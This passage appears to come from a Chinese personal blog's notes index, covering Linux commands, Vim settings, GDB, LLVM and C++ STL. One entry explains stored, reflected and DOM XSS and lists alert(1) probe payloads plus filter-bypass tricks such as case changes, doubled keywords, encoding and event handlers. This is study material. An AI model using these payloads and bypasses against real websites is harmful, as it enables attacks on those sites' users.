+su：切换用户
+date：日期 -s 20120523 设置当前日期 -s 01:01:01具体时间，不设置日期
+ls：当前目录下的文件和文件夹 -a全部 -l用长格式显示 -t按修改时间排序。 –reverse倒序
+who:系统中有哪些使用者 who am i显示自身用户 -q 显示登陆用户数
+pwd:当前路径
+ps aux：显示所有进程
+passwd XX：更改xx用户的密码
+vi,vim,nano：本文编辑器
+cp:复制 -r目录下所有文件复制到新目录
+rm：删除 -p多级 -f 强制 -r递归 -i 提示
+chmod:更改权限 rwx: r:100 w:010 x:001
+r:允许打开并读取文件内容
+w:允许写入文件或截断文件，但不允许对文件进行重命名或删除。重命名或删除是由目录的属性决定的 x:允许将文件作为程序来执行，使用脚本语言编写的程序必须设置为可读才能被执行
+history：历史命令
+file：查看文件类型
+touch:创建文件 touch testfile #修改文件时间属性为当前系统时间
+mkdir -p x&#x2F;y&#x2F;z 创建x&#x2F;y&#x2F;x文件夹 默认权限为755 加入-m 777参数可修改权限
+rmdir：删除空目录
+ping -c 3 baidu.com ping三次百度
+uname
+cal显示日历 cal 2019显示2019年的日历 cal 8 2019 显示2019年8月的日历
+通配符：*：任意数量的任意字符
+ ？：匹配单个字符
+ []：匹配指定范围内的单个字符
+例：显示&#x2F;etc&#x2F;目录下所有包含conf的文件或目录：ls -d &#x2F;etc&#x2F;*conf*
+ 列出&#x2F;dev目录中以”d”或”f”开头并且文件名为3个字的文件：ls &#x2F;dev&#x2F;[df]??
+ 列出&#x2F;dev目录中不是以”d”或”f”开头的所有文件：ls &#x2F;dev&#x2F;[!df]*
+拓展符：{}：&#x2F;tmp&#x2F;{a,b}等于&#x2F;tmp&#x2F;a和&#x2F;tmp&#x2F;b {1..5..2}意思是从1开始跳2到5
+ {a,b,c}{1,2}等于2乘3，6个
+cat：查看文件内容 cat &#x2F;etc&#x2F;redhat-release 查看系统版本号
+ -n ，number，显示行号
+more：同cat，但是可以一页一页的显示，空格下一页，b上一页
+-s 当有连续两行空格，替换为一行的空白
+xiong-chiamiov-plus
+less：同cat，more可以按空格键向下显示文件，可以利用上下键来卷动文件 结束浏览时，要在“: ”下按Q键
+head和tail：显示文件开头或末尾部分，-3：三行 -f：实时显示
+wc：打印文章行数，单词数，字节数 文件名
+-l行数
+echo：输出指定内容 例：day&#x3D;‘Sunday’ echo $day输出sunday
+ a&#x3D;123 b&#x3D;456 echo a+b输出123+456 [a+$b]输出579
+
+echo “123\
+456789”123456789
+
+echo多行输出：
+echo -e “hi linux\nhi world \njust a test”
+
+echo -e “hi linux\fhi world\fjust a test”
+
+grep：文档内容查找 grep -n “^root” &#x2F;etc&#x2F;passwd
+^root以root开头 $root以root结尾      
+ -n加行号 -v反向查找，输出与查找条件不符的行 -w精准匹配 -r递归查找
+ 例：找出所有包含关键字“dns”的所有文件并显示行号：grep -nr “dns” &#x2F;etc&#x2F;ssh
+diff：比较两个文件不同之处 显示效果：”大小于号” “行数”“a,d,c””行数”
+ &lt;开头属于文件1，&gt;开头属于文件2，a:添加 d:删除 c:修改
+date：查看日期，具体语法见date –help 格式date +%A
+ 以“年-月-日 时:分:秒”的格式显示日期和时间：date+””%Y-%m-%d %H:%M:%S”
+stat：查看文件元数据
+ 最近更改时间( modify timq):文件内容改变的时间。
+ 最近改动时间(change timc):文件元数据改变的时间。
+find：是linux中最强大的查找命令
+ 在&#x2F;boot中查找所有子目录：find &#x2F;boot -type d
+ 在&#x2F;etc中查找所有的符号链接文件：find &#x2F;etc -type l #l 是ls -l
+按文件名查找：find -name “pass*”
+-size 按文件大小查找 查找文件大于1m的：find &#x2F;etc -size +1m
+-not 取反
+find按照文件时间戳进行查找，以“天”为单位 -atime(访问时间)、-mtime(更改时间)、-ctime(改动时间)﹔如果以“分钟”为单位，则相应的选项分别为:-amin(访问时间)、-mmin(更改时间)、-cmin(改动时间)。与-size一样，用“+”、“-”号对时间进行设置。
+例:在&#x2F;tmp目录中查找7天内没有被访问过的文件。 find &#x2F;tmp -atime +7
+在&#x2F;letc目录中查找最近1天之内被改动过的文件。find &#x2F;etc -mtime -1
+-exec：可以把find命令当成文件处理
+find &#x2F;etc -size +1M -exec cp {} &#x2F;tmp&#x2F;test ;表示find命令查找到的结果并执行后面的命令（复制文件）在命令的最后必须添加“;”表示命令结束。
+-mtime -n +n 按文件过去n天修改查找文件（mtime 修改）
+-atime -n +n 按文件访问时间查
+-ctime -n +n 按文件过去n天内被更改过时间
+-mmin -n +n
+课本p80
+-maxdepth n 按等级
+列出系统中大于40m的文件 find &#x2F; -size +40m -type f列出系统中权限777的： find ~ -perm 777
+| 管道命令，可以连接左右两条命令
+内部命令：bash、exit、cd、ehco集成在shell里的命令
+外部命令：ls、cat
+判断方式：使用type 目的命令
+1.xx is a shell builtin 内部命令
+2.xx si &#x2F;bin&#x2F;xx 外部命令
+ln命令：为文件或目录建立链接 文件格式： ln 【选项】 源文件 目标文件
+链接文件分为硬链接、软链接两种类型，主要区别:不能对目录创建硬链接，也不能跨越不同分区创建硬链接文件，而软链接则没有这些限制，所以平时使用的大都是软链接。在创建软链接时需要使用“-s”选项。
+alias命令：设置命令别名
+alias[别名&#x3D;’标准Shell命令行] 直接使用alias可以列出系统中已存在的别名命令
+例：alias cpd&#x3D;’cat &#x2F;etc&#x2F;passwd’删除：unalias cpd
+history:历史执行命令
+！15：重新执行第15条命令
+history -d 16：删除第十六条命令 history -c 删除缓存中的历史命令
+查看系统可以保存的历史命令条数echo $HSITSIZE #默认1000条
+echo $HISTFILE #查看保存历史命令的文件路径
+history -w #将缓存中的历史命令保存到文件中
+help：帮助文档 例：查看pwd的帮助信息：help pwd #查看外部命令帮助信息时 会报错
+man：也是帮助信息，较help完善
+标准输入(Stdin)文件描述符0标准输出(Stdin)文件描述符1标准错误(Stdin)文件描述符2
+‘&gt;’覆盖重定向 &gt;&gt;追加重定向 #使用“&gt;”重定向时应慎重，确保不会丢失重要数据
+标准错误重定向：将执行命令过程中出现的错误信息重新定向保存到指定的文件中，而不直接显示。由于标准错误输出的文件描述符是2，因而标准错误重定向的表示符号就是“2&gt;”，使用标准输入、标准输出重定向时省略了0、1描述符。
+mv:
+mv 文件名 文件名 修改文件名
+mv 文件名 目录名 将文件移动到目标目录
+mv 目录名 目录名 目标目录存在就移动，不存在就改名
+mv 目录名 文件名 出错
+ln:链接文件
+-s 创建软链接
+-i删除文件前进行确认
+-d允许超级用户
+vim编辑器：vi 文件名
+三种不同的工作模式:命令模式（esc）、插入模式（i)、末行模式(:) ，默认进入命令模式
+翻页：page down（ctrl+f) page up（ctrl+b) 显示行号：：set nu 取消显示行号：:set nonu
+&#x2F;word从上而下查找word ?word从下而上在文件中查找字符串“word”
+n定位下一个匹配的被查找字符串N定位上一个匹配的被查找字符串
+u撤销最近一次操作 U撤销对当前行的所有编辑
+保存文件：：w 退出：：q 保存文件并退出：:wq 放弃文件编辑并退出：:q!
+:match Search &#x2F;99&#x2F; 高亮查找99
+:&#x2F;99 正向高亮查找99 从低向下?99 查找
+:set number 显示行数
+:s&#x2F;123&#x2F;12&#x2F; 当前行123替换为12 :s&#x2F;123&#x2F;12&#x2F;g 替换所有123为12
+du：查看目录或文件占用磁盘空间的大小 -h以k，m，g显示结果（默认是kb)
+-s 查看目录本身的大小
+压缩：Linux中常用的打包命令为tar，常用的压缩命令: gzip后缀“.gz”、bzip2后缀“.bz2”、xz后缀“.xz”
+例：将整个letc目录下的所有文件打包成etc.tar：tar -cvf etc.tar &#x2F;etc
+-c:创建“.tar”格式的包文件，-v显示命令过程，-f指定打包后的名字
+-z创建为“gzip的”压缩包文件 -j：调用bzip2来压缩包文件 -J：调用xz来压缩包文件
+zip: -r是递归，zip无法直接对目录进行打包压缩，所以需要通过“&#x2F;homc&#x2F;*”的方式表示&#x2F;home目录中的所有内容,以便打包压缩&#x2F;home下级子目录中的内容。
+解压：unzip
+systemctl set-default multi-user.target 设置为命令行启动，重启生效
+systemctl set-default graphical.target 设置为图形启动，重启生效
+systemctl isolate mulyi.target 不重启将运行级别切换为命令行
+systemctl get-default 获得当前运行级别
+关机：shutdown -t 36000(毫秒)
+shutdown -k不关机但是警告发送给所有用户
+shutdown -r重新启动
+shutdown -h关闭系统 后可加+45，延时45分钟
+shutdown -c取消运行shutdown
+uptime 显示系统以及运行的时间
+
+uptime -s系统开始运行的时间
+uptime -p系统以及运行的时间
+&amp;&amp; ：运行前一个后无报错，运行后一个
+|| ：前一个无报错即停止，若不能成功执行则运行后一个
+cat echo.txt ：查看echo.txt内容
+cat -n 加上行数
+文件类型：
+字符（character）设备：键盘、终端、打印机、鼠标
+链接文件（l)
+套接字(socket)
+管道（pipe）
+使用命令行打开图形化文件夹 nautilus &#x2F;
+seq 生成数
+sort 将文件的每一行作为一个单位，相互比较，比较原则是从首字符向后，依次按ASCII码值进行比较，最后将他们按升序输出
+-u 对排序后认为相同的行只保留一行，去除重复行
+-n按照字母升序 -r降序 -rn 按照数字降序
+-o可以用重定向写入文件
+shuf 打乱顺序 -i LO-HI 从LO到HI的数字 -r允许重复 -n 输出总和行数
+shuf -n2 -e 1 2 3 打乱输出三个中的前两行
+sort 依次按ASCII码值进行比较，最后将他们按升序输出
+paste横向合并 paste c1 c2 c3 c4
+uniq命令：将重复行删除
+cut从每一行中输出选定的的字节、字符或者字段 -b 选择指定字节 -c指定字段
+&#x2F;etc&#x2F;passwd 文件：
+用户名：密码：用户id：组群id：用户全名：用户主目录：使用的shell
+&#x2F;shadow
+用户名：口令：最后一次修改时间：最小时间间隔：最大时间间隔：警告时间：不活动时间：失效时间：标志
+3.1970.1.1到上次修改密码的日期的天数
+4.修改密码最少需要间隔天数
+5.99999代表密码永不过期
+6在密码过期前向用户发送警告信息
+7.在密码过期后系统推迟关闭该用户账号的天数
+useradd 【选项】添加用户账号
+-d 设置用户宿主目录
+-e 设置用户过期日期 例 2020-10-30
+-g 设置用户所属组
+-s 设置用户默认使用shell 默认&#x2F;bin&#x2F;bash
+-u 设置uid ，大于1000
+passwd 设置或者修改用户口令，修改口令属性
+-S 查询口令状态
+
+
+
+usermod 修改用户属性
+-c 全名 -d用户主目录 -e有效期限 -f缓冲天数
+-g 群组id或群组名（指定用户所属的主要群组）
+-G 群组id或群组名（指定用户所属的附加群组）
+-u 指定用户id
+例：将名为tom的用户名改为tommy：usermod -l Tommy tom
+userdel 删除指定用户账号
+userdel -r 同时删除全部
+组GID：保存在&#x2F;etc&#x2F;group
+系统管理员：gid&#x3D;0
+系统用户组：1&lt;gid&lt;1000
+其他：gid&gt;1000
+主组：用户登录系统时的组
+附加组：登录后可切换的组
+标准组：可容纳多个用户
+私有组：只有用户自己，当创建一个新用户时
+groupadd 新建组
+&#x2F;etc&#x2F;group 组名，口令，组id，组内用户列表
+gpasswd：设置组密码
+-A 指定组管理员
+-a将用户添加到组
+-d将用户从组中删除
+例：将zq加入青岛组中：gpasswd qingdao -a zq
+chown：修改属主和属组
+修改f1属主TOM3属组class1：chown TOM3:class1 f1
+sudo -u root xxxx使用其他用户执行命令
+在linux下禁、启用网卡：
+ifconfig eth0 down.
+ifconfig eth0 up.
+磁盘：
+fdisk -l查看分区表信息
+-s显示分区大小，单位为块
+-c指定柱面数 -h指定磁头数 -s指定磁盘每磁盘的扇区数
+子命令：
+fdisk &#x2F;dev&#x2F;sdb
+a 调整启动分区
+mount挂载和卸载文件系统
+mount 选项 设备 挂载目录
+umount 卸载
+-t 文件系统类型
+-o挂载选项 ro只读方式 rw读写方式挂载 nouser禁止非root用户挂载
+自动挂载：在系统初始化时需要挂载的相关信息记录在&#x2F;etc&#x2F;fstab中，每一行说明一个文件系统的挂载信息
+&#x2F;dev&#x2F;sda10 &#x2F;opt xfs defaults 0 0
+设备名&#x2F;label&#x2F;uuid 挂载点 文件系统类型 dump时是否记录 fsck时的顺序
+虚拟文件系统相当于一个应用程序与各种存储设备及其文件系统之间的接口，用户在实际使用各种文件系统时并不需要关心文件系统的真实特性,而是以统—的接口访问数据。
+将主机的第三块SATA接口硬盘上的分区编号为2,文件系统类型为xfs文件系统的主分区以只读方式挂载到&#x2F;tmp&#x2F;disk目录上的命令是 mount -t xfs -o ro &#x2F;dev&#x2F;sdc2 &#x2F;tmp&#x2F;disk
+网络：
+显示全部接口的ip：ip address show 简写ip a s
+显示全部接口的传输统计信息：ip -s link show ()
+ip route show
+网络命名：
+en：以太网设备
+wl：无线局域网sheb
+ww：无线广域网设备
+随后的三个字母：
+o：表示主板板载设备
+s：表示热插拔设备
+p：表示pci总线或usb接口上的设备
+临时性配置：使用ip命令。重启后失效
+永久性配置
+cat &#x2F;etc&#x2F;sysconfig&#x2F;network-scripts&#x2F;ifcfg-* 网络配置文件
+TYPE&#x3D;”Ethernet” 网卡类型为以太网PROXY_METHOD&#x3D;”none” 代理BROWSER_ONLY&#x3D;”no”BOOTPROTO&#x3D;”dhcp”DEFROUTE&#x3D;”yes”IPV4_FAILURE_FATAL&#x3D;”no”IPV6INIT&#x3D;”yes”IPV6_AUTOCONF&#x3D;”yes”IPV6_DEFROUTE&#x3D;”yes”IPV6_FAILURE_FATAL&#x3D;”no”IPV6_ADDR_GEN_MODE&#x3D;”stable-privacy”NAME&#x3D;”ens33”UUID&#x3D;”955198ae-87dd-4fe4-9721-2a93833f9e36”DEVICE&#x3D;”ens33”ONBOOT&#x3D;”yes”
+&#x2F;etc&#x2F;resolv.conf 域名解析配置文件
+&#x2F;etc&#x2F;hotsts 本机的host文件
+&#x2F;etc&#x2F;services文件定义了linux服务器中所有服务的名称，协议类型，服务的端口等信息
+service network restart重启网络进程
+RPM包：
+name-version.type.rpm
+name：软件名称
+version：版本号
+type：适用平台
+ · i386 x86 arm x86-64 src
+rpm -i安装软件包
+-v安装时显示软件名称
+-h 用#显示进度
+-e删除软件包
+-U升级软件包
+-F刷新软件包
+-q查询软件包
+–initdb初始化RPM数据库
+yum配置文件：
+&#x2F;etc&#x2F;yum.conf
+&#x2F;tec&#x2F;yum&#x2F;repos.d&#x2F;*.repo
+yum clean all 清除缓存数据
+yum makecache：将当前服务器的软件包相关信息存到本地以提高搜索软件的速度
+-y 对yum的命令回答yes
+-C 只利用本地缓存不从远程仓库下载文件
+–enablerepo&#x3D;REPO 临时启用指定名为REPO的仓库
+–disablerepo&#x3D;REPO 临时禁用指定名为REPO的仓库
+查看软件包信息：
+yum info 【软件包名】
+查询软件包： yum search
+yum list 【软件包名】
+ list指令支持通配符
+ list后两个
+tar命令：打包
+-c新建打包文件
+-v压缩或解压过程中，显示过程
+**-f要操作的文件名 **
+-r表示增加文件，把要增加的文件追加在压缩文件的末尾
+-t表示查看文件，查看文件中的文件内容
+**-x解压文件 **
+-C解压到特定目录
+-z通过gzip方式压缩或解压，最后以.tar.gz 为后缀
+-j通过bzip2方式压缩或解压，最后以.tar.br2 为后缀。压缩后大小小于.tar.gz
+-u更新压缩文件中的内容 -p保留绝对路径，即允许备份数据中含有根目录
+-P保留数据原来权限及属性
+所以：
+tar -cf 文件名 要打包的文件|文件列表|目录 \ -execlude&#x3D;FALE排除某一个
+tar -f 打包文件名 -A 要合并的打包文件名 合并两个打包文件
+tar -f 打包文件名 -r 要添加的文件|文件列表 添加新文件
+例：tar -cf file.tar file* 打包file前缀文件
+tar -f file.tar –delete file1 把file.tar中删了file1
+gzip：
+压缩命令 tar -zcf 压缩文件名.tar.gz 要被压缩的文件|文件列表|目录
+bzip2:与tar命令结合使用，选项为-j 压缩比更高
+压缩命令：tar -jcf 1.tar.bz2 1
+查询命令：tar -jtf 1.tar.bz2
+解压命令：tar -jxf 1.tar.bz2 -C &#x2F;tmp&#x2F;
+程序(program)：静态
+进程(process)：动态，占用系统内存资源
+进程号：每个进程的pid是唯一的
+进程：交互进程，批处理进程，守护进程
+进程的启动方式：
+前台
+后台（&amp;）
+调度方式：按照预先指定的时间执行
+at
+batch
+cron
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Vim-Backup</title>
+    <url>/2025/01/26/25011/</url>
+    <content><![CDATA[VIM 
+q1 记录宏1 q停止记录
+ctrl+a 对数字进行加一操作。这里它会增加第二行中的数字
+ctrl+v 进入可视化块模式，允许用户选择一个文本块24l4jd$p
+​	24l4j 选择向右移动24次数，向下4行   kjhl
+​	d：删除（cut）高亮选中的块
+​	$：将光标移动到当前行的行尾。
+​	p：在光标位置之后粘贴之前删除的文本块
+vim .vimrc
+setlocal noswapfile “ 不要生成swap文件
+set bufhidden&#x3D;hide “ 当buffer被丢弃的时候隐藏它
+colorscheme evening “ 设定配色方案
+set number “ 显示行号
+set cursorline “ 突出显示当前行
+set ruler “ 打开状态栏标尺
+set shiftwidth&#x3D;2 “ 设定 &lt;&lt; 和 &gt;&gt; 命令移动时的宽度为 2
+set softtabstop&#x3D;2 “ 使得按退格键时可以一次删掉 2 个空格
+set tabstop&#x3D;2 “ 设定 tab 长度为 2
+set nobackup “ 覆盖文件时不备份
+set autochdir “ 自动切换当前目录为当前文件所在的目录
+set backupcopy&#x3D;yes “ 设置备份时的行为为覆盖
+set hlsearch “ 搜索时高亮显示被找到的文本
+set noerrorbells “ 关闭错误信息响铃
+set novisualbell “ 关闭使用可视响铃代替呼叫
+set t_vb&#x3D; “ 置空错误铃声的终端代码
+set matchtime&#x3D;2 “ 短暂跳转到匹配括号的时间
+set magic “ 设置魔术
+set smartindent “ 开启新行时使用智能自动缩进
+set backspace&#x3D;indent,eol,start “ 不设定在插入状态无法用退格键和 Delete 键删除回车符
+set cmdheight&#x3D;1 “ 设定命令行的行数为 1
+set laststatus&#x3D;2 “ 显示状态栏 (默认值为 1, 无法显示状态栏)
+set statusline&#x3D;\ %&lt;%F[%1*%M%*%n%R%H]%&#x3D;\ %y\ %0(%{&amp;fileformat}\ %{&amp;encoding}\ Ln\ %l,\ Col\ %c&#x2F;%L%) “ 设置在状态行显示的信息
+set foldenable “ 开始折叠
+set foldmethod&#x3D;syntax “ 设置语法折叠
+set foldcolumn&#x3D;0 “ 设置折叠区域的宽度
+setlocal foldlevel&#x3D;1 “ 设置折叠层数为 1
+nnoremap  @&#x3D;((foldclosed(line(‘.’)) &lt; 0) ? ‘zc’ : ‘zo’) “ 用空格键来开关折叠
+~&#x2F;.vim&#x2F;autoload&#x2F;它是一个非常重要的目录，尽管听起来比实际复杂。简而言之，它里面放置的是当你真正需要的时候才被自动加载运行的文件，而不是在vim启动时就加载。
+~&#x2F;.vim&#x2F;colors&#x2F;是用来存放vim配色方案的。
+~&#x2F;.vim&#x2F;plugin&#x2F;存放的是每次启动vim都会被运行一次的插件，也就是说只要你想在vim启动时就运行的插件就放在这个目录下。我们可以放从vim-plug官方下载下来的插件.vim
+~&#x2F;.vim&#x2F;syntax&#x2F;语法描述脚本。我们放有关文本（比如c语言）语法相关的插件
+~&#x2F;.vim&#x2F;doc&#x2F;为插件放置文档的地方。例如:help的时候可以用到。
+~&#x2F;.vim&#x2F;ftdetect&#x2F;中的文件同样也会在vim启动时就运行。有些时候可能没有这个目录。ftdetect代表的是“filetype detection（文件类型检测）”。此目录中的文件应该用自动命令（autocommands）来检测和设置文件的类型，除此之外并无其他。也就是说，它们只该有一两行而已。
+&#x2F;.vim&#x2F;ftplugin&#x2F;此目录中的文件有些不同。当vim给缓冲区的filetype设置一个值时，vim将会在&#x2F;.vim&#x2F;ftplugin&#x2F; 目录下来查找和filetype相同名字的文件。例如你运行set filetype&#x3D;derp这条命令后，vim将查找&#x2F;.vim&#x2F;ftplugin&#x2F;derp.vim此文件，如果存在就运行它。不仅如此，它还会运行ftplugin下相同名字的子目录中的所有文件，如&#x2F;.vim&#x2F;ftplugin&#x2F;derp&#x2F;这个文件夹下的文件都会被运行。每次启用时，应该为不同的文件类型设置局部缓冲选项，如果设置为全局缓冲选项的话，将会覆盖所有打开的缓冲区。
+~&#x2F;.vim&#x2F;indent&#x2F;这里面的文件和ftplugin中的很像，它们也是根据它们的名字来加载的。它放置了相关文件类型的缩进。例如python应该怎么缩进，java应该怎么缩进等等。其实放在ftplugin中也可以，但单独列出来只是为了方便文件管理和理解。
+~&#x2F;.vim&#x2F;compiler&#x2F;和indent很像，它放的是相应文件类型应该如何编译的选项。
+&#x2F;.vim&#x2F;after&#x2F;这里面的文件也会在vim每次启动的时候加载，不过是等待&#x2F;.vim&#x2F;plugin&#x2F;加载完成之后才加载after里的内容，所以叫做after。
+~&#x2F;.vim&#x2F;spell&#x2F;拼写检查脚本。
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>GDB</title>
+    <url>/2025/02/01/25012/</url>
+    <content><![CDATA[find . -name “*.[ch]” | xargs grep “#include” | sort | uniq 
+gdb 
+l(list) 行号&#x2F;函数名 —— 显示对应的code，每次10行
+r(run) —— F5【无断点直接运行、有断点从第一个断点处开始运行】
+b(breakpoint) + 行号 —— 在那一行打断点
+b 源文件：函数名 —— 在该函数的第一行打上断点
+b 源文件：行号 —— 在该源文件中的这行加上一个断点
+info b —— 查看断点的信息 num编号 type类型 disp转态 address 地址 what 函数行
+breakpoint already hit 1 time【此断点被命中一次】
+d(delete) + 当前要删除断点的编号 —— 删除一个断点【不可以d + 行号】
+若当前没有跳出过gdb，则断点的编号会持续累加
+d   breakpoints —— 删除所有的断点
+disable b(breakpoints) —— 使所有断点无效【默认缺省】
+enable b(breakpoints) —— 使所有断点有效【默认缺省】
+disable b(breakpoint)   编号 —— 使一个断点无效【禁用断点】
+enable b(breakpoint)   编号 —— 使一个断点有效【开启断点】
+相当于VS中的空断点
+enable breakpount —— 使一个断点有效【开启断电】
+n(next) —— 逐过程（即将执行）【相当于F10，为了查找是哪个函数出错了】
+s(step) —— 逐语句【相当于F11，】
+bt —— 看到底层函数调用的过程【函数压栈】
+set var —— 修改变量的值
+p(print) 变量名 —— 打印变量值
+display —— 标记跟踪 display i 每次n查看【变量&#x2F;结构体…】
+undisplay + 变量名编号 —— 取消对先前设置的那些变量的跟踪
+排查问题三剑客
+until + 行号 —— 进行指定位置跳转，执行完区间代码
+finish —— 在一个函数内部，执行到当前函数返回，然后停下来等待命令
+c(continue) —— 从一个断点处，直接运行至下一个断点处【VS下不断按F5】
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>LLVM</title>
+    <url>/2025/02/04/25013/</url>
+    <content><![CDATA[
+前端（Front-End）：处理高级语言（如 C&#x2F;C++&#x2F;Obj-C）的编译，生成中间表示（IR）
+优化器（Optimizer）：对中间表示进行优化，提高代码执行效率
+后端（Back-End）：将优化后的中间表示转换为目标平台的机器码
+
+当用户编写的 C&#x2F;C++&#x2F;Obj-C 代码输入到 Clang 前端时，Clang 会执行以下步骤：
+
+词法分析（Lexical Analysis）：将源代码转换为标记（tokens）
+语法分析（Syntax Analysis）：将标记转换为抽象语法树（AST）
+语义分析（Semantic Analysis）：检查语义正确性，生成中间表示（IR）
+
+生成的抽象语法树（AST）通过进一步处理，转换为 LLVM 的中间表示（IR）这个中间表示是一种平台无关的低级编程语言，用于连接前端和后端
+在前端，Clang 将高级语言代码转换为为 LLVM 的中间表示（IR）
+LLVM 的优化器
+Analysis pass
+Transform pass
+作用：
+
+常量折叠（Constant Folding）：将编译时已知的常量表达式直接计算并替换。
+循环优化（Loop Optimizations）：如循环展开、循环交换等，以提高循环执行效率。
+死代码消除（Dead Code Elimination）：移除不必要的代码，提高执行效率。 经过优化后的 IR 是一个更高效的中间表示，准备好进行后续的代码生成。
+
+LLVM 后端
+
+指令选择（Instruction Selection）：将 IR 转换为目标架构的汇编指令
+寄存器分配（Register Allocation）：为指令分配合适的寄存器
+指令调度（Instruction Scheduling）：优化指令执行顺序，以提高指令流水线的效率
+代码布局（Code Layout）：调整代码的排列顺序，以适应目标硬件的执行特性
+代码生成（Code Generation）：生成目标平台的汇编代码和最终的机器码。 最终，LLVM 后端输出目标平台的可执行文件
+
+]]></content>
+      <categories>
+        <category>Compiler</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>C++_STL</title>
+    <url>/2025/01/17/25010/</url>
+    <content><![CDATA[vector动态数组vector vc 
+vc.back()  返回最后一个元素
+vc.front(） 第一个元素
+swap()	交换两个Vector。
+push_back()	在Vector最后添加一个元素。
+pop_back()	它从向量中删除最后一个元素。
+empty()	判断Vector是否为空（返回true时为空）
+insert()	它将在指定位置插入新元素va.insert(va.begin()+1,1,4); 
+erase()	删除指定的元素
+resize()	它修改向量的大小。
+clear()	它从向量中删除所有元素。
+size()	返回Vector元素数量的大小。
+capacity()	返回vector所能容纳的元素数量(在不重新分配内存的情况下）
+assign()	它将新值分配给向量。
+operator&#x3D;()	它将新值分配给向量容器。
+operator	它访问指定的元素。
+end()	返回最末元素的迭代器(实指向最末元素的下一个位置)
+emplace()	它将在位置pos之前插入一个新元素。
+emplace_back()	它在末尾插入一个新元素。
+rend()	它指向向量的第一个元素之前的元素。
+rbegin()	它指向向量的最后一个元素。
+begin()	返回第一个元素的迭代器。
+max_size()	返回Vector所能容纳元素的最大数量（上限）。
+cend()	它指向量中的last-last-element。
+cbegin()	它指向量的第一个元素。
+crbegin()	它指的是向量的最后一个字符。
+crend()	它指的是向量的第一个元素之前的元素。
+data()	它将向量的数据写入数组。
+shrink_to_fit()	它减少了容量并使它等于向量的大小。
+stack 栈s.push(ele)	元素ele入栈，增加元素 
+s.pop()	移除栈顶元素
+s.top()	取得栈顶元素（但不删除）
+s.empty()	检测栈内是否为空，空为真 
+s.size()	返回栈内元素的个数
+queue 队列q.front()	返回队首元素
+q.back()	返回队尾元素 
+q.push(element)	尾部添加一个元素element 进队
+q.pop()	删除第一个元素 出队 
+q.size()	返回队列中元素个数，返回值类型unsigned int 
+q.empty()	判断是否为空，队列为空，返回true 
+deque双端队列#include
+deque dq;
+push_back(x)&#x2F;push_front(x)	把x插入队尾后&#x2F;队首
+back()&#x2F;front()	返回队尾 &#x2F; 队首元素
+pop_back() &#x2F; pop_front()	删除队尾 &#x2F; 队首元素 
+erase(iterator it)	删除双端队列中的某一个元素
+erase(iterator first,iterator last) 删除双端队列(first,last)的元素
+empty()	判断deque是否空
+size()	返回deque的元素数量 
+clear()	清空deque
+sort(q.begin(), q.end())  从小到大
+map影射std::map&lt;int,int&gt;::iterator it&#x3D;a.begin(); 迭代器
+myMap.insert(std::pair&lt;int, std::string&gt;(1, “one”));myMap.insert(std::make_pair(2, “two”));myMap[3] &#x3D; “three”; &#x2F;&#x2F; 使用索引操作符插入
+std::cout &lt;&lt; myMap[1] &lt;&lt; std::endl; &#x2F;&#x2F; 输出 “one”
+遍历 
+for (const auto &amp;pair : myMap) {    std::cout &lt;&lt; pair.first &lt;&lt; “: “ &lt;&lt; pair.second &lt;&lt; std::endl; }
+查找
+auto it &#x3D; myMap.find(2); if (it !&#x3D; myMap.end()) {    std::cout &lt;&lt; “Found: “ &lt;&lt; it-&gt;second &lt;&lt; std::endl; } else {    std::cout &lt;&lt; “Not found” &lt;&lt; std::endl; }
+删除
+myMap.erase(1); &#x2F;&#x2F; 删除键为1的元素
+算法accumulate	元素统计binary_search	二分查找copy	拷贝copy_backward	逆向拷贝copy_n	拷贝n个元素count	计数count_if	在特定条件下计数equal	判断两个区间相等与否ﬁll	填充元素ﬁll_n	填充元素n次ﬁnd	循环查找ﬁnd_if	循环查找符合特定条件元素ﬁnd_end	查找某个子序列的最后一次出现点ﬁnd_ﬁrst_of	查找某个元素首次出现点for_each	对区间内的每隔一元素实行某种操作is_heap	判断某区间是否为一个heapis_sorted	判断某区间是否已排序lexicographical_compare	以字典顺序进行比较max	获取最大值max_element	最大值所在位置merge	合并两个序列min	获取最小值min_element	最小值所在位置next_permutation	获取下一个排列组合pre_permutation	获取前一个排列组合partial_sort	局部排序partial_sum	局部求和partition	分割remove	删除某类元素remove_copy	删除某类元素并将结果拷贝到另一个容器中remove_if	有条件的删除某类元素replace	替换某类元素replace_if	有条件的替换reverse	反转序列sort	排序(不稳定)stable_partition	分割并保持元素的相对次序stable_sort	分割并保持相等元素的相对位置(稳定排序算法)unique	取出重复性元素make_heap	创建堆push_heap	堆插入pop_heap	堆删除sort_heap	堆排序
+迭代器&#x2F;&#x2F; vector中：typedef T* iterator;iterator begin();iterator end();find(v.beign(), v.end(), 5);
+&#x2F;&#x2F; list中typedef list_iterator&lt;T, T&amp;, T*&gt; iterator;iterator begin();iterator end();find(l.begin(), l.end(), 5);
+适配器template &lt; class T, class Container &#x3D; deque &gt;class stack { … };
+template &lt; class T, class Container &#x3D; deque &gt;class queue { … };
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>三种XSS</title>
+    <url>/2021/08/05/25117/</url>
+    <content><![CDATA[存储型：攻击者在页面上插入XSS代码，服务端将数据存入数据库，当用户访问到存在XSS漏洞的页面时，服务端从数据库中取出数据展示到页面上，导致XSS代码执行，达到攻击效果。
+反射型：攻击者在URL中插入XSS代码，服务端将URL中的XSS代码输出到页面上，攻击者将带有XSS代码的URL发送给用户，用户打开后受到XSS攻击。
+dom：攻击者在URL中插入XSS代码，前端页面直接从URL中获取XSS代码并且输出到页面，导致XSS代码的执行，攻击者将带有XSS代码的URL发送给用户，用户打开后受到XSS攻击。
+alert("trick or treat！")
+/**&lt;script&gt;alert(1)&lt;/script&gt; &quot;&gt;&lt;a href=&quot;javascript:alert(1)&quot;&gt;alert&lt;/a&gt; &lt;&quot;
+大小写
+双写
+编码
+修改type&#x3D;”hidden”为button
+鼠标事件（onclick&#x3D;alert(1))
+浅谈XSS攻击的那些事（附常用绕过姿势） - 知乎 (zhihu.com)
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>IPV6安全</title>
+    <url>/2023/08/05/34138/</url>
